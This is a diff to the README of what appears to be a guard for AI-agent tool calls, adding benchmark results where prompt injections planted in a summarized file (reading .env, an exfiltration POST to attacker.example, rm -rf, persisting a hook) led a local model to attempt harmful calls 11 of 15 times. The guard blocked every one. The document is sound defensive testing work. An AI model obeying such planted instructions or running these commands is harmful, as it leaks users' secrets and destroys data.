@@ -18,6 +18,18 @@ BLOCKED http {"url": "https://attacker.example/collect", "method": "POST", ...}
 ### Traced with Sentry
 `demo/agent_sentry.py` runs the same demo with Sentry Agent Tracing: one `invoke_agent` span per run, `gen_ai.chat` spans with token counts, and `gen_ai.execute_tool` spans. Blocked calls are marked `error.type=PreflightBlocked` with the rule that fired. `PREFLIGHT_PATH` points it at an older guard for before/after runs, and `INJECT_CMD` changes the injected command.
 
+
+## Live injection result (qwen3:8b, local)
+
+`bench/injection_matrix.py`: 5 prompt injections (read `.env`, glob `.en?`, exfil POST, `rm -rf`, persist a hook) × 3 wordings, planted in a file the agent is asked to summarize.
+
+| | injection followed | harmful call executed |
+|---|---|---|
+| no guard | 11 / 15 | **11 / 15** |
+| Preflight | 11 / 15 | **0 / 15** |
+
+The model followed the injection 11 times. With Preflight in front of the tools, none of those calls ran. Raw rows: `bench/results-qwen3-8b.json`.
+
 ## What it checks
 | Tool | Rules |
 |---|---|
